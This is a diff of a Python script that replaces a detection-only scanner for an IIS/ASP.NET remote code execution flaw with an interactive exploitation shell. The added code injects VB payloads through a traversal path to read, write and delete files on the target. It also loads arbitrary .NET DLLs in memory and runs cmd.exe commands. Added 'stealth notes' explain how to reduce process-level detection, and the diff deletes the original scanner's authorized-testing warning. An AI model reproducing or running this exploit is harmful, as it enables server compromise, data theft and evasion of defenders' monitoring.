@@ -1,52 +1,50 @@
 #!/usr/bin/env python3
-"""NemesIIS (CVE-2026-142748) exposure scanner - self-contained, no exploit kit.
 
-Single-file, stdlib-only. Confirms CVE-2026-142748 on IIS / ASP.NET Framework
-hosts by a SAFE execution oracle: the only injected VB sets a random response
-header (X-Nemesiis) and ends the request. There is NO command, shell, file-write,
-or marker-drop capability in this file by design, so it can be shared with teams
-who should be able to *detect* the bug but not *weaponize* it.
+# OPERATIONAL / STEALTH NOTES
+#
+# - whoami, pwd, ls, cat, read-b64, write-b64, rm, and clr run as CLR code in
+#   the exploited ASP.NET worker (w3wp.exe). They do not call WScript.Shell,
+#   Process.Start, cmd.exe, PowerShell, or another subprocess.
+# - Each prompt creates a randomized VB static-constructor payload and sends one
+#   fresh stock-page exploit request. Results use the HTTP response body; input
+#   header names are randomized instead of using X-Cmd or X-Nemesiis.
+# - Ordinary read-only built-ins drop no custom executable, script, or web shell.
+#   write-b64 intentionally creates/overwrites its named file; rm removes one.
+# - clr sends a small managed DLL in a randomized request header, loads it with
+#   Assembly.Load(byte[]) inside w3wp.exe, creates E, and invokes E.R(). The DLL
+#   is not written to target disk by this loader, but remains in the app-pool
+#   AppDomain until that pool recycles.
+# - When the component/depth are omitted, discovery tries the embedded WinSxS
+#   corpus and 8/12/16 depths with randomized in-process result-header markers.
+#   Those probes still create conspicuous traversal/compiler requests. Pin both
+#   arguments after learning them to make later sessions zero-preflight.
+# - Prefixing an input with ! is the sole explicit non-stealth escape: it uses
+#   the original WScript.Shell + cmd.exe channel and has normal child-process
+#   telemetry. There is never an automatic fallback to it.
+# - This is lower-process-visibility, not artifact-free. IIS/proxy request logs,
+#   vbc.exe and Temporary ASP.NET Files activity, loaded dynamic assemblies, and
+#   the file/network effects requested by the operator remain detectable.
+# - Built-ins need no payload cleanup. Recycle the app pool to clear loaded CLR
+#   assemblies; clear compilation caches only when restoring a disposable lab.
+#
+"""Standalone stock-page NemesIIS in-process interactive channel.
 
-  !!  HONEST SCOPE NOTE  !!
-  A returned header proves attacker-controlled VB executed in the IIS worker, so
-  this scanner still drives the vulnerable carrier. It is authorized-testing
-  tooling, not a harmless banner grab. It simply carries no built-in command
-  execution. Run it only against systems you are authorized to test.
+Pin the WinSxS component and multidot depth for zero-preflight operation, or
+omit either value to discover it through an embedded component corpus and
+randomized in-process response-header probes.  After selection, each operator
+command is carried by one independent exploit request.  Built-in verbs execute
+inside w3wp.exe.  Prefixing a command with ! explicitly selects the noisier
+cmd.exe fallback.
 
-Accuracy model (why this beats the common public scanners)
-----------------------------------------------------------
-The Dec-2026 patch changes no network banner, so remote scanning can *confirm*
-vulnerable but can never *prove* patched. The verdict is therefore a trichotomy:
-
-  CONFIRMED_VULNERABLE  - benign VB provably executed (oracle nonce returned).
-  IN_SCOPE_UNCONFIRMED  - IIS/ASP.NET Framework host, but no corpus component +
-                          depth executed. NOT "patched": could be a corpus miss,
-                          unusual web-root depth, C#-default page, debug=true, or
-                          a normalizing proxy. Confirm patch state with an
-                          authenticated assembly-version check.
-  OUT_OF_SCOPE          - did not fingerprint as IIS/ASP.NET and marker probes did
-                          not execute. By default such hosts are still probed (a load
-                          balancer can strip Server/X-Powered-By and intercept the
-                          .aspx scope probe); use --fast to hard-gate instead,
-                          or --skip-fingerprint for a known target behind an LB.
-  UNREACHABLE          - connection failed.
-
-It iterates the whole WinSxS corpus x every depth before concluding UNCONFIRMED,
-because single-component/single-depth probes produce false negatives.
-
-Usage
------
-  ./nemesiis_scanner.py http://host
-  ./nemesiis_scanner.py 10.0.0.0/24 --fast -c 50 # fingerprint-first triage
-  ./nemesiis_scanner.py 10.0.0.0/24 --scheme both -c 50 --json out.json --csv out.csv
-  ./nemesiis_scanner.py 10.0.0.1-20 --port 8080
-  cat targets.txt | ./nemesiis_scanner.py           # URLs / IPs / CIDRs / ranges
+The memory loader expects a managed DLL containing a public, parameterless
+class named E with a public parameterless instance method R.  R's return value
+is written to the HTTP response body.  The DLL can read any configuration it
+needs through System.Web.HttpContext.Current.Request.Headers.
 """
+
 import argparse
-import concurrent.futures
-import csv as csvmod
-import ipaddress
-import json
+import base64
+import html
 import random
 import re
 import socket
@@ -56,15 +54,13 @@ import sys
 import urllib.parse
 from pathlib import Path
 
-# --- carrier constants -------------------------------------------------------
-SMART = "”"                     # U+201D right double quote: closes the VB string
-LS = " "                        # U+2028 line separator: VB line terminator
-DEFAULT_MULTIDOT_COUNTS = (8, 12, 16)
 
-# --- embedded default WinSxS corpus (base aspnet_webadmin components) ---------
-# Overridable with --winsxs-list FILE or one/more --winsxs-component NAME.
-# Keep current with the companion harvester (Get-NemesIISWinSxS.ps1).
-DEFAULT_WINSXS = [
+SMART = "\u201d"
+LS = "\u2028"
+MAX_STOCK_COMPONENT = 250
+MAX_HEADER_VALUE = 8192
+DEFAULT_MULTIDOTS = (8, 12, 16)
+KNOWN_COMPONENTS = (
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e62aa92153a1f37b",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_f151494915932ca3",
     "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_9e7d724a3f25ca75",
@@ -111,12 +107,9 @@ DEFAULT_WINSXS = [
     "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9232.17020_none_af63048d2745eb39",
     "arm64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_9e7d71a83f25cbb9",
     "arm64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_a7bb9ee803f27e02",
-]
-
-COMPONENT_RE = re.compile(r"^[A-Za-z0-9_.-]{1,180}$")
+)
 
 
-# --- HTTP (raw, so the literal carrier bytes are preserved) ------------------
 class Response:
     def __init__(self, raw):
         self.raw = raw
@@ -155,14 +148,25 @@ def decode_chunked(body):
     return bytes(out)
 
 
-def raw_request(parsed, target, timeout=12.0):
+def raw_request(parsed, target, headers, timeout):
     port = parsed.port or (443 if parsed.scheme == "https" else 80)
     sock = socket.create_connection((parsed.hostname, port), timeout=timeout)
     sock.settimeout(timeout)
     if parsed.scheme == "https":
-        sock = ssl._create_unverified_context().wrap_socket(sock, server_hostname=parsed.hostname)
+        sock = ssl._create_unverified_context().wrap_socket(
+            sock, server_hostname=parsed.hostname)
     host = parsed.hostname if parsed.port is None else f"{parsed.hostname}:{parsed.port}"
-    wire = (f"GET {target} HTTP/1.1\r\nHost: {host}\r\nConnection: close\r\n\r\n").encode("latin1")
+    lines = [f"GET {target} HTTP/1.1", f"Host: {host}", "Connection: close"]
+    for name, value in headers.items():
+        if not re.fullmatch(r"[A-Za-z][A-Za-z0-9-]{0,62}", name):
+            raise ValueError("invalid HTTP header name")
+        if any(char in value for char in "\r\n"):
+            raise ValueError("header value cannot contain CR or LF")
+        if len(value.encode("latin1")) > MAX_HEADER_VALUE:
+            raise ValueError(
+                f"header value is too large ({len(value)} bytes; limit {MAX_HEADER_VALUE})")
+        lines.append(f"{name}: {value}")
+    wire = ("\r\n".join(lines) + "\r\n\r\n").encode("latin1")
     sock.sendall(wire)
     out = bytearray()
     try:
@@ -175,13 +179,11 @@ def raw_request(parsed, target, timeout=12.0):
         pass
     finally:
         sock.close()
-    return Response(bytes(out))
+    return Response(bytes(out)), wire
 
 
-# --- benign marker carrier (detection only; no command channel) --------------
-def vb_string_compact(value):
-    """VB string expression with path-sensitive chars emitted via Chr()."""
-    unsafe = set('"\\/%#?:*<>|') | {SMART, "“", "„", "＂", "\r", "\n"}
+def vb_string(value):
+    unsafe = set('\"\\/%#?:*<>|') | {SMART, "\u201c", "\u201e", "\uff02", "\r", "\n"}
     pieces, plain = [], []
 
     def flush():
@@ -202,21 +204,7 @@ def vb_string_compact(value):
     return "&".join(pieces) if pieces else SMART + SMART
 
 
-def marker_lines(nonce):
-    """The ONLY injected VB this tool can emit: set a response header and end.
-
-    No process start, no shell, no file write. Swapping these lines for anything
-    else is out of scope for this scanner and intentionally not provided here.
-    """
-    return [
-        "Dim r=HttpContext.Current.Response",
-        "r.Headers(" + vb_string_compact("X-Nemesiis") + ")=" + vb_string_compact(nonce),
-        "r.End",
-    ]
-
-
 def stock_payload(lines):
-    """VB type-initializer breakout used by the application-independent chain."""
     suffix = "".join(random.choice(string.ascii_uppercase) for _ in range(5))
     return (
         ":" + SMART + ",1)" + LS + "#If P=0" + LS + "End Sub" + LS
@@ -225,14 +213,16 @@ def stock_payload(lines):
     )
 
 
-def stock_carrier_path(component, winsxs_component, multidots=8):
+def stock_carrier_path(component, winsxs_component, multidots):
     if not re.fullmatch(r"[A-Za-z0-9_.-]{1,180}", winsxs_component):
         raise ValueError("invalid WinSxS component")
-    if len(component) > 250:
-        raise ValueError("payload too long")
-    quoted = urllib.parse.quote(component, safe=",()':")
+    if len(component) > MAX_STOCK_COMPONENT:
+        raise ValueError(
+            f"generated VB payload is {len(component)} characters; stock limit is "
+            f"{MAX_STOCK_COMPONENT}")
     if not 3 <= multidots <= 40:
-        raise ValueError("multidot count must be 3..40")
+        raise ValueError("multidot count must be between 3 and 40")
+    quoted = urllib.parse.quote(component, safe=",()':")
     triples = "/".join(["..."] * multidots)
     parent_count = multidots + 6
     promoted = "\\.." * parent_count
@@ -242,283 +232,290 @@ def stock_carrier_path(component, winsxs_component, multidots=8):
     )
 
 
-def send_marker(parsed, winsxs_component, nonce, timeout, multidots):
-    component = stock_payload(marker_lines(nonce))
-    path = stock_carrier_path(component, winsxs_component, multidots)
-    return raw_request(parsed, path, timeout)
+def random_header(exclude=()):
+    excluded = set(exclude)
+    while True:
+        name = "".join(random.choice(string.ascii_letters) for _ in range(6))
+        if name.lower() not in {value.lower() for value in excluded}:
+            return name
 
 
-def load_winsxs_components(path):
-    values = []
-    try:
-        lines = Path(path).read_text(encoding="utf-8").splitlines()
-    except (OSError, UnicodeError) as error:
-        raise ValueError(f"cannot read WinSxS corpus {path!r}: {error}") from error
-    for n, line in enumerate(lines, 1):
-        value = line.partition("#")[0].strip()
-        if not value:
+def header_expr(name):
+    return "c.Request.Headers(" + vb_string(name) + ")"
+
+
+def discover_profile(parsed, components, multidot_counts, timeout, print_request):
+    print(f"[*] deriving profile with at most {len(components) * len(multidot_counts)} "
+          "randomized in-process probes")
+    for multidots in multidot_counts:
+        for component_name in components:
+            result_name = random_header()
+            nonce = "".join(random.choice(string.ascii_uppercase + string.digits)
+                            for _ in range(10))
+            lines = [
+                "Dim c=HttpContext.Current",
+                "c.Response.Headers(" + vb_string(result_name) + ")="
+                + vb_string(nonce) + ":c.Response.End",
+            ]
+            payload = stock_payload(lines)
+            path = stock_carrier_path(payload, component_name, multidots)
+            if print_request:
+                print("GET " + path + " HTTP/1.1")
+            try:
+                response, _ = raw_request(parsed, path, {}, timeout)
+            except OSError as error:
+                raise RuntimeError(f"profile discovery connection failed: {error}") from error
+            if response.headers.get(result_name.lower()) == nonce:
+                print(f"[+] derived component={component_name}; multidots={multidots}")
+                return component_name, multidots
+    raise RuntimeError(
+        "profile discovery found no executing carrier; pin a newer component with "
+        "--winsxs-component if the embedded servicing corpus is stale")
+
+
+def operation(verb, argument):
+    """Return (VB lines, randomized request headers, display label)."""
+    if verb == "whoami":
+        return [
+            "Dim c=HttpContext.Current",
+            "c.Response.Write(System.Security.Principal.WindowsIdentity.GetCurrent().Name):c.Response.End",
+        ], {}, "whoami"
+
+    if verb == "pwd":
+        return [
+            "Dim c=HttpContext.Current",
+            "c.Response.Write(Environment.CurrentDirectory):c.Response.End",
+        ], {}, "pwd"
+
+    if verb == "ls":
+        name = random_header()
+        path = argument or "."
+        return [
+            "Dim c=HttpContext.Current",
+            "c.Response.Write(String.Join(vbLf,IO.Directory.GetFileSystemEntries("
+            + header_expr(name) + "))):c.Response.End",
+        ], {name: path}, "ls"
+
+    if verb == "cat":
+        require(argument, "cat <remote-path>")
+        name = random_header()
+        return [
+            "Dim c=HttpContext.Current",
+            "c.Response.Write(IO.File.ReadAllText(" + header_expr(name) + ")):c.Response.End",
+        ], {name: argument}, "cat"
+
+    if verb == "read-b64":
+        require(argument, "read-b64 <remote-path>")
+        name = random_header()
+        return [
+            "Dim c=HttpContext.Current",
+            "c.Response.Write(Convert.ToBase64String(IO.File.ReadAllBytes("
+            + header_expr(name) + "))):c.Response.End",
+        ], {name: argument}, "read-b64"
+
+    if verb == "write-b64":
+        path, encoded = split_write(argument)
+        path_name = random_header()
+        data_name = random_header((path_name,))
+        base64.b64decode(encoded, validate=True)
+        return [
+            "Dim c=HttpContext.Current",
+            "IO.File.WriteAllBytes(" + header_expr(path_name)
+            + ",Convert.FromBase64String(" + header_expr(data_name) + ")):c.Response.End",
+        ], {path_name: path, data_name: encoded}, "write-b64"
+
+    if verb == "rm":
+        require(argument, "rm <remote-path>")
+        name = random_header()
+        return [
+            "Dim c=HttpContext.Current",
+            "IO.File.Delete(" + header_expr(name) + "):c.Response.End",
+        ], {name: argument}, "rm"
+
+    if verb == "clr":
+        require(argument, "clr <local-managed-dll>")
+        raw = Path(unquote(argument)).read_bytes()
+        if raw[:2] != b"MZ":
+            raise ValueError("CLR payload does not begin with an MZ header")
+        encoded = base64.b64encode(raw).decode("ascii")
+        name = random_header()
+        return [
+            "Dim c=HttpContext.Current,a=Reflection.Assembly.Load(Convert.FromBase64String("
+            + header_expr(name) + "))",
+            "c.Response.Write(a.CreateInstance(" + vb_string("E") + ").R):c.Response.End",
+        ], {name: encoded}, "clr"
+
+    if verb == "!":
+        require(argument, "!<legacy shell command>")
+        name = random_header()
+        return [
+            "Dim c=HttpContext.Current",
+            "Dim o=CreateObject(" + vb_string("WScript.Shell") + ").Exec("
+            + header_expr(name) + ")",
+            "c.Response.Write(o.StdOut.ReadAll()):c.Response.End",
+        ], {name: "cmd /d /c (" + argument + ") 2>&1"}, "legacy-cmd"
+
+    raise ValueError(f"unsupported operation {verb!r}; enter help for the available verbs")
+
+
+def require(value, usage):
+    if not value:
+        raise ValueError("usage: " + usage)
+
+
+def unquote(value):
+    value = value.strip()
+    if len(value) >= 2 and value[0] == value[-1] and value[0] in "\"'":
+        return value[1:-1]
+    return value
+
+
+def split_write(argument):
+    require(argument, "write-b64 <remote-path> :: <base64>")
+    path, separator, encoded = argument.rpartition(" :: ")
+    if not separator or not path or not encoded:
+        raise ValueError("usage: write-b64 <remote-path> :: <base64>")
+    return unquote(path), encoded.strip()
+
+
+def parse_line(line):
+    if line.startswith("!"):
+        return "!", line[1:].strip()
+    verb, _, argument = line.partition(" ")
+    return verb.lower(), unquote(argument)
+
+
+def body_error(response):
+    body = html.unescape(response.text())
+    for pattern in (
+        r"Compiler Error Message:\s*</b>\s*([^<]{0,260})",
+        r"Parser Error Message:\s*</b>\s*([^<]{0,260})",
+        r"Exception Details:\s*</b>\s*([^<]{0,260})",
+    ):
+        match = re.search(pattern, body, re.I)
+        if match:
+            return re.sub(r"\s+", " ", match.group(1)).strip()
+    return ""
+
+
+def send_operation(parsed, component_name, multidots, verb, argument, timeout, print_request):
+    lines, headers, label = operation(verb, argument)
+    payload = stock_payload(lines)
+    path = stock_carrier_path(payload, component_name, multidots)
+    if print_request:
+        print("GET " + path + " HTTP/1.1")
+        for name, value in headers.items():
+            print(f"{name}: <{len(value)} bytes>")
+    response, _ = raw_request(parsed, path, headers, timeout)
+    if response.status != 200:
+        detail = body_error(response)
+        raise RuntimeError(
+            f"{label} returned HTTP {response.status}"
+            + (f" ({detail})" if detail else "")
+        )
+    output = response.text()
+    if output:
+        print(output, end="" if output.endswith("\n") else "\n")
+    elif label == "write-b64":
+        print("[+] write-b64 completed")
+
+
+def validate_templates(component_name, multidots):
+    samples = (
+        ("whoami", ""),
+        ("pwd", ""),
+        ("ls", "."),
+        ("cat", "C:\\x"),
+        ("read-b64", "C:\\x"),
+        ("write-b64", "C:\\x :: QQ=="),
+        ("rm", "C:\\x"),
+        ("!", "whoami"),
+    )
+    for verb, argument in samples:
+        lines, _, _ = operation(verb, argument)
+        payload = stock_payload(lines)
+        stock_carrier_path(payload, component_name, multidots)
+        print(f"{verb:10} payload={len(payload)}/{MAX_STOCK_COMPONENT}")
+    # The CLR template is independent of the payload's byte length.
+    name = random_header()
+    lines = [
+        "Dim c=HttpContext.Current,a=Reflection.Assembly.Load(Convert.FromBase64String("
+        + header_expr(name) + "))",
+        "c.Response.Write(a.CreateInstance(" + vb_string("E") + ").R):c.Response.End",
+    ]
+    payload = stock_payload(lines)
+    stock_carrier_path(payload, component_name, multidots)
+    print(f"{'clr':10} payload={len(payload)}/{MAX_STOCK_COMPONENT}")
+
+
+def shell(parsed, component_name, multidots, timeout, print_request):
+    print("[+] standalone in-process NemesIIS channel ready (no profile probing)")
+    print("[+] verbs: whoami, pwd, ls, cat, read-b64, write-b64, rm, clr, help, exit")
+    print("[!] prefix ! explicitly uses the detectable cmd.exe fallback")
+    while True:
+        try:
+            line = input("IIS-CLR> ").strip()
+        except (EOFError, KeyboardInterrupt):
+            print()
+            return 0
+        if not line:
             continue
-        if not COMPONENT_RE.match(value):
-            raise ValueError(f"invalid WinSxS component at {path}:{n}")
-        if value not in values:
-            values.append(value)
-    if not values:
-        raise ValueError(f"WinSxS corpus {path!r} contains no component names")
-    return values
-
-
-# --- target expansion --------------------------------------------------------
-def expand_hosts(token):
-    token = token.strip()
-    if not token:
-        return []
-    if "://" in token:
-        return [token]
-    if "/" in token:
+        if line.lower() in {"exit", "quit"}:
+            return 0
+        if line.lower() == "help":
+            print("whoami | pwd | ls [remote-path] | cat <remote-path>")
+            print("read-b64 <remote-path> | write-b64 <remote-path> :: <base64>")
+            print("rm <remote-path> | clr <local-managed-dll> | !<legacy shell command> | exit")
+            continue
         try:
-            net = ipaddress.ip_network(token, strict=False)
-            hosts = [str(h) for h in net.hosts()]
-            return hosts or [str(net.network_address)]
-        except ValueError:
-            return [token]
-    m = re.fullmatch(r"(\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3})-(\d{1,3}(?:\.\d{1,3}\.\d{1,3}\.\d{1,3})?)", token)
-    if m:
-        try:
-            start = ipaddress.IPv4Address(m.group(1))
-            end_tok = m.group(2)
-            if "." in end_tok:
-                end = ipaddress.IPv4Address(end_tok)
-            else:
-                base = ".".join(m.group(1).split(".")[:3])
-                end = ipaddress.IPv4Address(f"{base}.{end_tok}")
-            if int(end) < int(start):
-                start, end = end, start
-            return [str(ipaddress.IPv4Address(i)) for i in range(int(start), int(end) + 1)]
-        except (ValueError, ipaddress.AddressValueError):
-            return [token]
-    return [token]
-
-
-def build_urls(host, schemes, port):
-    if "://" in host:
-        return [host]
-    netloc = f"{host}:{port}" if port else host
-    return [f"{scheme}://{netloc}/" for scheme in schemes]
-
-
-# --- scan logic --------------------------------------------------------------
-def fingerprint(parsed, timeout):
-    ev = {"server": "", "x_powered_by": "", "x_aspnet_version": "",
-          "root_status": None, "aspx_status": None, "aspnet_framework": False,
-          "reachable": False}
-    try:
-        resp = raw_request(parsed, parsed.path or "/", timeout)
-    except OSError as e:
-        ev["error"] = f"{type(e).__name__}: {e}"
-        return False, ev
-    ev["reachable"] = True
-    ev["root_status"] = resp.status
-    ev["server"] = resp.headers.get("server", "")
-    ev["x_powered_by"] = resp.headers.get("x-powered-by", "")
-    ev["x_aspnet_version"] = resp.headers.get("x-aspnet-version", "")
-
-    rnd = "".join(random.choice(string.ascii_lowercase) for _ in range(8))
-    try:
-        aspx = raw_request(parsed, f"/nemesiis-scope-{rnd}.aspx", timeout)
-        ev["aspx_status"] = aspx.status
-        body = aspx.text()
-    except OSError:
-        body = ""
-
-    is_iis = "microsoft-iis" in ev["server"].lower()
-    aspnet_fw = bool(ev["x_aspnet_version"]) or "asp.net" in ev["x_powered_by"].lower()
-    if re.search(r"System\.Web\.|ASP\.NET|/aspnet_client/|Runtime Error", body, re.I):
-        aspnet_fw = True
-    ev["aspnet_framework"] = aspnet_fw
-    return (is_iis or aspnet_fw), ev
-
-
-def confirm(parsed, components, multidot_counts, timeout, retries):
-    attempts = []
-    for component in components:
-        for dots in multidot_counts:
-            for _ in range(1, retries + 1):
-                nonce = "V" + "".join(random.choice(string.ascii_uppercase + string.digits)
-                                      for _ in range(9))
-                try:
-                    resp = send_marker(parsed, component, nonce, timeout, dots)
-                    status = resp.status
-                    executed = resp.headers.get("x-nemesiis") == nonce
-                except (ValueError, OSError) as e:
-                    attempts.append({"component": component, "dots": dots,
-                                     "status": 0, "error": type(e).__name__})
-                    continue
-                attempts.append({"component": component, "dots": dots, "status": status})
-                if executed:
-                    return True, {"component": component, "dots": dots,
-                                  "status": status, "attempts": attempts}
-                if status == 404 or status not in (0, 400, 414, 500, 502, 503, 504):
-                    break
-    return False, {"attempts": attempts}
-
-
-def scan_one(url, components, multidot_counts, timeout, retries,
-             skip_fingerprint, strict_scope=False):
-    parsed = urllib.parse.urlsplit(url)
-    if parsed.scheme not in {"http", "https"} or not parsed.hostname:
-        return {"target": url, "verdict": "ERROR", "reason": "not an http(s) origin", "evidence": {}}
-    if (parsed.path or "/").strip("/"):
-        parsed = urllib.parse.urlsplit(f"{parsed.scheme}://{parsed.netloc}/")
-    result = {"target": f"{parsed.scheme}://{parsed.netloc}/", "verdict": None,
-              "reason": "", "evidence": {}}
-
-    in_scope, fp = fingerprint(parsed, timeout)
-    result["evidence"]["fingerprint"] = fp
-    if not fp["reachable"]:
-        result["verdict"] = "UNREACHABLE"
-        result["reason"] = fp.get("error", "connection failed")
-        return result
-
-    # Scope handling for a reachable host that did not fingerprint as IIS/ASP.NET:
-    #   strict_scope      -> hard gate, do not probe (fast list triage, old behavior)
-    #   skip_fingerprint  -> treat as in scope (known target, e.g. IIS behind an LB)
-    #   default (soft)    -> probe anyway; a load balancer can strip Server/X-Powered-By
-    #                        and intercept the .aspx scope probe, so marker execution is
-    #                        the real signal. Only fall to OUT_OF_SCOPE if it also misses.
-    believed_in_scope = in_scope or skip_fingerprint
-    if not believed_in_scope and strict_scope:
-        result["verdict"] = "OUT_OF_SCOPE"
-        result["reason"] = (f"not a reachable IIS + ASP.NET Framework host "
-                            f"(server={fp['server']!r}, x-powered-by={fp['x_powered_by']!r})")
-        return result
-
-    executed, ev = confirm(parsed, components, multidot_counts, timeout, retries)
-    result["evidence"]["confirm"] = ev
-    if executed:
-        result["verdict"] = "CONFIRMED_VULNERABLE"
-        prefix = "" if believed_in_scope else "fingerprint-negative host, but "
-        result["reason"] = (f"{prefix}benign VB executed via {ev['component']} "
-                            f"(multidots={ev['dots']}, HTTP {ev['status']})")
-    elif believed_in_scope:
-        result["verdict"] = "IN_SCOPE_UNCONFIRMED"
-        result["reason"] = (f"IIS/ASP.NET host; {len(ev['attempts'])} probes did not execute. "
-                            "NOT proof of patched - confirm with an authenticated "
-                            "System.Web.dll version check.")
-    else:
-        # Soft-probed a fingerprint-negative host and nothing executed: out of scope,
-        # but note it was probed so the verdict is not mistaken for a skipped host.
-        result["verdict"] = "OUT_OF_SCOPE"
-        result["reason"] = (f"not an IIS/ASP.NET fingerprint "
-                            f"(server={fp['server']!r}, x-powered-by={fp['x_powered_by']!r}); "
-                            f"soft-probed anyway, {len(ev['attempts'])} probes did not execute")
-    return result
-
-
-VERDICT_TAG = {
-    "CONFIRMED_VULNERABLE": "[VULN]",
-    "IN_SCOPE_UNCONFIRMED": "[????]",
-    "OUT_OF_SCOPE":         "[----]",
-    "UNREACHABLE":          "[dead]",
-    "ERROR":                "[err ]",
-}
+            verb, argument = parse_line(line)
+            send_operation(parsed, component_name, multidots, verb, argument,
+                           timeout, print_request)
+        except Exception as error:
+            print(f"[-] {type(error).__name__}: {error}")
 
 
 def main():
-    p = argparse.ArgumentParser(description=__doc__,
-                                formatter_class=argparse.RawDescriptionHelpFormatter)
-    p.add_argument("targets", nargs="*",
-                   help="URLs, IPs, CIDRs (10.0.0.0/24), or ranges (10.0.0.1-20)")
-    p.add_argument("-l", "--list", help="file of targets, one per line")
-    p.add_argument("-c", "--concurrency", type=int, default=10, help="parallel hosts (default: 10)")
-    p.add_argument("--scheme", choices=["http", "https", "both"], default="http",
-                   help="scheme for bare IP/host/CIDR targets (default: http)")
-    p.add_argument("--port", type=int, default=None, help="port for bare targets")
-    p.add_argument("--winsxs-list", help="external WinSxS corpus file (overrides the embedded default)")
-    p.add_argument("--winsxs-component", action="append",
-                   help="explicit WinSxS component to try (repeatable; overrides the corpus)")
-    p.add_argument("--multidots", action="append", type=int, help="traversal depth (repeatable; default 8,12,16)")
-    p.add_argument("--retries", type=int, default=2, help="retries per transient response (default: 2)")
-    p.add_argument("--timeout", type=float, default=12.0)
-    p.add_argument("--skip-fingerprint", action="store_true",
-                   help="treat every reachable host as in scope (known IIS target, e.g. behind an LB)")
-    p.add_argument("--fast", "--strict-scope", dest="strict_scope", action="store_true",
-                   help="fingerprint first and skip marker probes for hosts that fail it "
-                        "(--strict-scope is an alias)")
-    p.add_argument("--json", help="write full results (with evidence) to this file")
-    p.add_argument("--csv", help="write a flat summary to this file")
-    args = p.parse_args()
+    parser = argparse.ArgumentParser(description=__doc__)
+    parser.add_argument("target", help="website origin, e.g. http://10.211.55.13")
+    parser.add_argument("--interactive", action="store_true", required=True,
+                        help="start the only supported mode")
+    parser.add_argument("--winsxs-component",
+                        help="pin an aspnet_webadmin component; omit to derive from embedded corpus")
+    parser.add_argument("--multidots", type=int,
+                        help="pin physical-root profile; omit to derive from 8, 12, and 16")
+    parser.add_argument("--timeout", type=float, default=10.0)
+    parser.add_argument("--print-request", action="store_true",
+                        help="print the carrier and randomized header names, but not values")
+    parser.add_argument("--dry-run", action="store_true",
+                        help="validate every built-in payload without making a request")
+    args = parser.parse_args()
 
-    raw = list(args.targets)
-    if args.list:
-        raw += [l.strip() for l in Path(args.list).read_text().splitlines()
-                if l.strip() and not l.strip().startswith("#")]
-    if not sys.stdin.isatty():
-        raw += [l.strip() for l in sys.stdin if l.strip() and not l.strip().startswith("#")]
-    if not raw:
-        p.error("no targets (pass URLs/IPs/CIDRs, -l FILE, or pipe them on stdin)")
+    parsed = urllib.parse.urlsplit(args.target)
+    if parsed.scheme not in {"http", "https"} or not parsed.hostname:
+        parser.error("target must be an http(s) website origin")
+    if (parsed.path or "/").strip("/"):
+        parser.error("stock mode targets the website origin, not a page URL")
 
-    schemes = ["http", "https"] if args.scheme == "both" else [args.scheme]
-    seen, targets = set(), []
-    for tok in raw:
-        for host in expand_hosts(tok):
-            for url in build_urls(host, schemes, args.port):
-                if url not in seen:
-                    seen.add(url)
-                    targets.append(url)
-    if not targets:
-        p.error("no valid targets after expansion")
-
-    if args.winsxs_component:
-        components = args.winsxs_component
-    elif args.winsxs_list:
-        try:
-            components = load_winsxs_components(args.winsxs_list)
-        except ValueError as e:
-            p.error(str(e))
+    if args.dry_run:
+        validate_templates(args.winsxs_component or KNOWN_COMPONENTS[0],
+                           args.multidots or DEFAULT_MULTIDOTS[0])
+        return 0
+    if args.winsxs_component is not None and args.multidots is not None:
+        component_name, multidots = args.winsxs_component, args.multidots
+        # Validate pinned values before opening the interactive loop.
+        stock_carrier_path(stock_payload(["Dim x=1"]), component_name, multidots)
+        print(f"[+] pinned component={component_name}; multidots={multidots}; no preflight")
     else:
-        components = list(DEFAULT_WINSXS)
-    multidot_counts = args.multidots or list(DEFAULT_MULTIDOT_COUNTS)
-
-    print(f"[*] scanning {len(targets)} target(s); {len(components)} components x "
-          f"{len(multidot_counts)} depths; concurrency={args.concurrency}", file=sys.stderr)
-
-    results = []
-    with concurrent.futures.ThreadPoolExecutor(max_workers=args.concurrency) as pool:
-        futs = {pool.submit(scan_one, t, components, multidot_counts,
-                            args.timeout, args.retries, args.skip_fingerprint,
-                            args.strict_scope): t
-                for t in targets}
-        for fut in concurrent.futures.as_completed(futs):
-            r = fut.result()
-            results.append(r)
-            print(f"{VERDICT_TAG.get(r['verdict'], '[?]')} {r['target']:40s} "
-                  f"{r['verdict']:22s} {r['reason']}")
-
-    order = {"CONFIRMED_VULNERABLE": 0, "IN_SCOPE_UNCONFIRMED": 1,
-             "OUT_OF_SCOPE": 2, "UNREACHABLE": 3, "ERROR": 4}
-    results.sort(key=lambda r: order.get(r["verdict"], 9))
-    counts = {}
-    for r in results:
-        counts[r["verdict"]] = counts.get(r["verdict"], 0) + 1
-    print("[*] summary: " + "  ".join(f"{k}={v}" for k, v in sorted(counts.items())), file=sys.stderr)
-
-    if args.json:
-        Path(args.json).write_text(json.dumps(results, indent=2))
-        print(f"[*] JSON written: {args.json}", file=sys.stderr)
-    if args.csv:
-        with open(args.csv, "w", newline="") as fh:
-            w = csvmod.writer(fh)
-            w.writerow(["target", "verdict", "reason", "server", "x_powered_by",
-                        "x_aspnet_version", "winning_component", "winning_dots"])
-            for r in results:
-                fp = r["evidence"].get("fingerprint", {})
-                cf = r["evidence"].get("confirm", {})
-                w.writerow([r["target"], r["verdict"], r["reason"], fp.get("server", ""),
-                            fp.get("x_powered_by", ""), fp.get("x_aspnet_version", ""),
-                            cf.get("component", ""), cf.get("dots", "")])
-        print(f"[*] CSV written: {args.csv}", file=sys.stderr)
-
-    return 0 if counts.get("CONFIRMED_VULNERABLE", 0) == 0 else 2
+        components = (args.winsxs_component,) if args.winsxs_component else KNOWN_COMPONENTS
+        multidot_counts = (args.multidots,) if args.multidots else DEFAULT_MULTIDOTS
+        try:
+            component_name, multidots = discover_profile(
+                parsed, components, multidot_counts, args.timeout, args.print_request)
+        except (ValueError, RuntimeError) as error:
+            parser.error(str(error))
+    return shell(parsed, component_name, multidots,
+                 args.timeout, args.print_request)
 
 
 if __name__ == "__main__":
